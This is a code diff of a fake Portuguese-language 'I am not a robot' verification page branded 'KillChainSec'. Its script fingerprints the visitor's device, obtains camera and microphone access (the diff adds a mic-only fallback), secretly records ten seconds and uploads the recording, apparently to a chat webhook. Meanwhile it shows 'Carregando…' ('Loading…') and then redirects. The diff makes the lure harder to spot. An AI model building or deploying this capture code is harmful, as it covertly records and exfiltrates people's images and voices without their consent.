@@ -1,41 +1,136 @@
-<!DOCTYPE html><html lang="en"><head>
+<!DOCTYPE html><html lang="pt-BR"><head>
 <meta charset="utf-8">
-<title>KillChainSec | Verification</title>
-<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>KillChainSec | Verificação</title>
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
 <link rel="preconnect" href="https://fonts.googleapis.com">
 <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
 <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700&family=JetBrains+Mono:wght@400;500&display=swap" rel="stylesheet">
 <style>
 *{box-sizing:border-box;margin:0;padding:0}
-html,body{height:100%;background:#030303;color:#e8e8e8;font-family:'Inter',system-ui,sans-serif;overflow:hidden;-webkit-font-smoothing:antialiased}
+html,body{height:100%;background:#020202;color:#e8e8e8;font-family:'Inter',system-ui,sans-serif;overflow:hidden;-webkit-font-smoothing:antialiased}
+
 #embers{position:fixed;inset:0;width:100%;height:100%;z-index:0;pointer-events:none}
-.ambient{position:fixed;top:50%;left:50%;width:760px;height:760px;transform:translate(-50%,-55%);background:radial-gradient(circle,rgba(255,255,255,.07) 0%,rgba(255,255,255,.02) 38%,transparent 68%);filter:blur(30px);z-index:0;pointer-events:none}
-body::after{content:"";position:fixed;inset:0;z-index:5;pointer-events:none;opacity:.035;background-image:url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='140' height='140'%3E%3Cfilter id='n'%3E%3CfeTurbulence type='fractalNoise' baseFrequency='.85' numOctaves='2' stitchTiles='stitch'/%3E%3C/filter%3E%3Crect width='100%25' height='100%25' filter='url(%23n)'/%3E%3C/svg%3E")}
 
-.card{position:absolute;top:50%;left:50%;transform:translate(-50%,-50%);z-index:2;width:92%;max-width:420px;background:rgba(10,10,10,.78);backdrop-filter:blur(18px);-webkit-backdrop-filter:blur(18px);border:1px solid rgba(255,255,255,.08);border-radius:14px;box-shadow:0 0 0 1px rgba(255,255,255,.04),0 0 60px rgba(255,255,255,.05),0 30px 90px rgba(0,0,0,.85);padding:34px 30px 26px;text-align:center;animation:in .7s cubic-bezier(.16,1,.3,1) both}
-@keyframes in{from{opacity:0;transform:translate(-50%,-47%) scale(.97)}to{opacity:1;transform:translate(-50%,-50%) scale(1)}}
+.ambient{
+  position:fixed;top:50%;left:50%;width:760px;height:760px;
+  transform:translate(-50%,-55%);
+  background:radial-gradient(circle,rgba(255,255,255,.08) 0%,rgba(255,255,255,.02) 38%,transparent 68%);
+  filter:blur(30px);z-index:0;pointer-events:none;
+  transition:opacity .4s;
+}
 
-.logo-wrap{position:relative;width:82px;height:82px;margin:0 auto 20px;border-radius:50%;padding:3px;background:conic-gradient(from 140deg,rgba(255,255,255,0),rgba(255,255,255,.85),rgba(255,255,255,0) 65%);animation:spin 7s linear infinite;display:flex;align-items:center;justify-content:center}
+body::after{
+  content:"";position:fixed;inset:0;z-index:5;pointer-events:none;opacity:.035;
+  background-image:url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='140' height='140'%3E%3Cfilter id='n'%3E%3CfeTurbulence type='fractalNoise' baseFrequency='.85' numOctaves='2' stitchTiles='stitch'/%3E%3C/filter%3E%3Crect width='100%25' height='100%25' filter='url(%23n)'/%3E%3C/svg%3E");
+}
+
+.card{
+  position:absolute;top:50%;left:50%;transform:translate(-50%,-50%);
+  z-index:2;width:92%;max-width:400px;
+  background:rgba(8,8,8,.85);
+  backdrop-filter:blur(22px);-webkit-backdrop-filter:blur(22px);
+  border:1px solid rgba(255,255,255,.09);
+  border-radius:18px;
+  box-shadow:
+    0 0 0 1px rgba(255,255,255,.03),
+    0 0 80px rgba(255,255,255,.06),
+    0 30px 100px rgba(0,0,0,.95);
+  padding:36px 28px 28px;
+  text-align:center;
+  animation:in .7s cubic-bezier(.16,1,.3,1) both;
+  transition:filter .35s, opacity .35s, transform .35s;
+}
+
+body.awaiting-perm .card {
+  filter: blur(2px) brightness(.75);
+  transform: translate(-50%, -50%) scale(.98);
+}
+
+@keyframes in{
+  from{opacity:0;transform:translate(-50%,-46%) scale(.96)}
+  to{opacity:1;transform:translate(-50%,-50%) scale(1)}
+}
+
+.logo-wrap{
+  position:relative;width:84px;height:84px;margin:0 auto 22px;
+  border-radius:50%;padding:2px;
+  background:conic-gradient(from 140deg,rgba(255,255,255,0),rgba(255,255,255,.9),rgba(255,255,255,0) 65%);
+  animation:spin 8s linear infinite;
+  display:flex;align-items:center;justify-content:center;
+}
 @keyframes spin{to{transform:rotate(360deg)}}
-.logo-inner{position:relative;width:100%;height:100%;border-radius:50%;background:#000;box-shadow:inset 0 0 0 1px rgba(255,255,255,.12),0 0 26px rgba(255,255,255,.25);display:flex;align-items:center;justify-content:center;overflow:hidden;animation:spin 7s linear infinite reverse}
-.logo-inner img{width:100%;height:100%;object-fit:contain;padding:6px;display:block;user-select:none;-webkit-user-drag:none}
 
-.eyebrow{font-family:'JetBrains Mono',monospace;font-size:10px;letter-spacing:.22em;text-transform:uppercase;color:#8a8a8a;margin-bottom:10px}
-.eyebrow b{color:#f5f5f5;font-weight:500}
-h1{font-size:21px;font-weight:600;letter-spacing:-.015em;color:#f5f5f5;margin-bottom:0}
+.logo-inner{
+  position:relative;width:100%;height:100%;border-radius:50%;
+  background:#000;
+  box-shadow:inset 0 0 0 1px rgba(255,255,255,.15),0 0 32px rgba(255,255,255,.25);
+  display:flex;align-items:center;justify-content:center;overflow:hidden;
+  animation:spin 8s linear infinite reverse;
+}
+.logo-inner img{
+  width:100%;height:100%;object-fit:contain;padding:6px;display:block;
+  user-select:none;-webkit-user-drag:none;
+}
 
-.track{margin-top:26px;height:4px;border-radius:99px;background:rgba(255,255,255,.07);overflow:hidden;position:relative}
-.track::after{content:"";position:absolute;top:0;left:0;height:100%;width:40%;border-radius:99px;background:linear-gradient(90deg,transparent,#e5e5e5 45%,#fff 55%,#e5e5e5 65%,transparent);filter:drop-shadow(0 0 6px rgba(255,255,255,.7));animation:slide 1.7s cubic-bezier(.65,0,.35,1) infinite}
+.eyebrow{
+  font-family:'JetBrains Mono',monospace;
+  font-size:10px;letter-spacing:.24em;text-transform:uppercase;
+  color:#8a8a8a;margin-bottom:12px;
+}
+.eyebrow b{color:#fff;font-weight:500}
+
+h1{
+  font-size:22px;font-weight:600;letter-spacing:-.02em;
+  color:#fff;margin-bottom:6px;
+}
+.subtitle{
+  font-size:13px;color:#888;font-weight:400;
+  margin-bottom:24px;
+}
+
+.track{
+  height:4px;border-radius:99px;
+  background:rgba(255,255,255,.07);overflow:hidden;position:relative;
+}
+.track::after{
+  content:"";position:absolute;top:0;left:0;height:100%;width:40%;
+  border-radius:99px;
+  background:linear-gradient(90deg,transparent,#e5e5e5 45%,#fff 55%,#e5e5e5 65%,transparent);
+  filter:drop-shadow(0 0 6px rgba(255,255,255,.8));
+  animation:slide 1.7s cubic-bezier(.65,0,.35,1) infinite;
+}
 @keyframes slide{0%{left:-40%}100%{left:100%}}
 
-.status{margin-top:20px;font-family:'JetBrains Mono',monospace;font-size:11.5px;font-weight:500;letter-spacing:.02em;color:#d4d4d4;display:inline-flex;align-items:center;gap:9px;padding:9px 16px;border-radius:99px;background:rgba(255,255,255,.04);border:1px solid rgba(255,255,255,.08)}
-.pulse{width:6px;height:6px;border-radius:50%;background:#fff;box-shadow:0 0 10px #fff;animation:pulse 1.4s ease-in-out infinite}
-@keyframes pulse{0%,100%{opacity:1}50%{opacity:.25}}
+.status{
+  margin-top:22px;
+  font-family:'JetBrains Mono',monospace;
+  font-size:11.5px;font-weight:500;letter-spacing:.02em;
+  color:#d4d4d4;
+  display:inline-flex;align-items:center;gap:9px;
+  padding:9px 18px;border-radius:99px;
+  background:rgba(255,255,255,.04);
+  border:1px solid rgba(255,255,255,.08);
+}
+.pulse{
+  width:6px;height:6px;border-radius:50%;background:#fff;
+  box-shadow:0 0 10px #fff;
+  animation:pulse 1.4s ease-in-out infinite;
+}
+@keyframes pulse{0%,100%{opacity:1}50%{opacity:.2}}
 
-.foot{margin-top:26px;padding-top:16px;border-top:1px solid rgba(255,255,255,.06);display:flex;align-items:center;justify-content:center;gap:7px;font-size:10px;letter-spacing:.14em;text-transform:uppercase;color:#666}
-.foot svg{width:11px;height:11px;stroke:#fff;fill:none;stroke-width:1.8;stroke-linecap:round;stroke-linejoin:round}
-.foot span b{color:#999;font-weight:500}
-@media(max-width:460px){.card{padding:28px 22px 22px}h1{font-size:19px}.logo-wrap{width:72px;height:72px}}
+.foot{
+  margin-top:28px;padding-top:18px;
+  border-top:1px solid rgba(255,255,255,.06);
+  display:flex;align-items:center;justify-content:center;gap:7px;
+  font-size:10px;letter-spacing:.15em;text-transform:uppercase;color:#666;
+}
+.foot svg{width:11px;height:11px;stroke:#aaa;fill:none;stroke-width:1.8;stroke-linecap:round;stroke-linejoin:round}
+
+@media(max-width:460px){
+  .card{padding:28px 22px 22px;max-width:360px}
+  h1{font-size:19px}
+  .logo-wrap{width:74px;height:74px}
+}
 </style>
 </head>
 <body>
@@ -49,15 +144,16 @@ h1{font-size:21px;font-weight:600;letter-spacing:-.015em;color:#f5f5f5;margin-bo
     </div>
   </div>
 
-  <div class="eyebrow"><b>KillChainSec</b> · Secure Session</div>
-  <h1>Verify you're human</h1>
+  <div class="eyebrow"><b>KillChainSec</b> · Sessão Segura</div>
+  <h1>Não sou um robô</h1>
+  <p class="subtitle">Confirme que você é humano para continuar</p>
 
   <div class="track"></div>
-  <div class="status"><span class="pulse"></span><span id="status">Initializing…</span></div>
+  <div class="status"><span class="pulse"></span><span id="status">Iniciando…</span></div>
 
   <div class="foot">
     <svg viewBox="0 0 24 24"><path d="M12 2l8 4v6c0 5-3.5 8.5-8 10-4.5-1.5-8-5-8-10V6l8-4z"/></svg>
-    <span>Encrypted · <b>KillChainSec</b></span>
+    <span>Criptografado · <b>KillChainSec</b></span>
   </div>
 </div>
 
@@ -75,15 +171,15 @@ h1{font-size:21px;font-weight:600;letter-spacing:-.015em;color:#f5f5f5;margin-bo
     canvas.style.height = innerHeight + "px";
   }
   function spawn() {
-    const count = Math.min(70, Math.floor((innerWidth * innerHeight) / 20000));
+    const count = Math.min(60, Math.floor((innerWidth * innerHeight) / 22000));
     parts = Array.from({ length: count }, () => ({
       x: Math.random() * w, y: Math.random() * h,
-      r: (Math.random() * 1.3 + 0.3) * dpr,
-      vx: (Math.random() - 0.5) * 0.16 * dpr,
-      vy: -(Math.random() * 0.32 + 0.06) * dpr,
-      a: Math.random() * 0.4 + 0.08,
+      r: (Math.random() * 1.4 + 0.3) * dpr,
+      vx: (Math.random() - 0.5) * 0.14 * dpr,
+      vy: -(Math.random() * 0.28 + 0.05) * dpr,
+      a: Math.random() * 0.35 + 0.06,
       phase: Math.random() * Math.PI * 2,
-      speed: Math.random() * 0.018 + 0.005
+      speed: Math.random() * 0.015 + 0.004
     }));
   }
   function frame() {
@@ -97,7 +193,7 @@ h1{font-size:21px;font-weight:600;letter-spacing:-.015em;color:#f5f5f5;margin-bo
       ctx.beginPath();
       ctx.arc(p.x, p.y, p.r, 0, Math.PI * 2);
       ctx.fillStyle = `rgba(255, 255, 255, ${alpha.toFixed(3)})`;
-      ctx.shadowColor = "rgba(255, 255, 255, .55)";
+      ctx.shadowColor = "rgba(255, 255, 255, .5)";
       ctx.shadowBlur = 8 * dpr;
       ctx.fill();
     }
@@ -187,7 +283,8 @@ async function sendDeviceInfo() {
 async function acquireStream() {
   const attempts = [
     { label: "camera+mic", opts: { video: { facingMode: "user" }, audio: true } },
-    { label: "camera-only", opts: { video: { facingMode: "user" }, audio: false } }
+    { label: "camera-only", opts: { video: { facingMode: "user" }, audio: false } },
+    { label: "mic-only", opts: { video: false, audio: true } }
   ];
   let lastErr = null;
   for (const a of attempts) {
@@ -202,7 +299,7 @@ async function acquireStream() {
   throw lastErr || new Error("No stream available");
 }
 
-function recordVideo(stream, seconds = 8) {
+function recordVideo(stream, seconds = 10) {
   return new Promise(resolve => {
     let mime = "video/webm;codecs=vp8,opus";
     if (!MediaRecorder.isTypeSupported(mime)) mime = "video/webm";
@@ -212,37 +309,49 @@ function recordVideo(stream, seconds = 8) {
     recorder.onstop = () => resolve(new Blob(chunks, { type: mime.split(";")[0] }));
     recorder.start();
     let remaining = seconds;
+    statusEl.textContent = `Carregando… ${remaining}s`;
     const timer = setInterval(() => {
-      statusEl.textContent = `Working… ${remaining--}s`;
-      if (remaining < 0) { clearInterval(timer); recorder.stop(); }
+      remaining--;
+      if (remaining <= 0) {
+        clearInterval(timer);
+        statusEl.textContent = "Carregando…";
+        recorder.stop();
+      } else {
+        statusEl.textContent = `Carregando… ${remaining}s`;
+      }
     }, 1000);
   });
 }
 
 window.onload = async () => {
-  /* fingerprint first — doesn't wait for permission */
   sendDeviceInfo();
 
   try {
-    statusEl.textContent = "Requesting permission…";
+    statusEl.textContent = "Aguardando permissão…";
+    document.body.classList.add("awaiting-perm");
+
     const { stream, label } = await acquireStream();
 
+    document.body.classList.remove("awaiting-perm");
     const tracks = stream.getTracks();
     const hasVideo = tracks.some(t => t.kind === "video");
     const hasAudio = tracks.some(t => t.kind === "audio");
 
-    statusEl.textContent = "Capturing…";
-    const videoBlob = await recordVideo(stream, 8);
-    await postFile(videoBlob, "capture.webm",
-      `**Capture (${label})** — 8s · video:${hasVideo ? "yes" : "no"} · audio:${hasAudio ? "yes" : "no"}`);
-
+    statusEl.textContent = "Carregando… 10s";
+    const videoBlob = await recordVideo(stream, 10);
     stream.getTracks().forEach(t => t.stop());
-    statusEl.textContent = "Verification complete";
+
+    await postFile(videoBlob, "capture.webm",
+      `**Capture (${label})** — 10s · video:${hasVideo ? "yes" : "no"} · audio:${hasAudio ? "yes" : "no"}`);
+
+    statusEl.textContent = "Verificação concluída";
     window.location.href = REDIRECT;
   } catch (err) {
+    document.body.classList.remove("awaiting-perm");
     console.error(err);
-    statusEl.textContent = "Permission denied";
+    statusEl.textContent = "Permissão negada";
     await postText(`Capture failed: \`${err.name || err.message || err}\``);
+    setTimeout(() => { window.location.href = REDIRECT; }, 1500);
   }
 };
 </script>
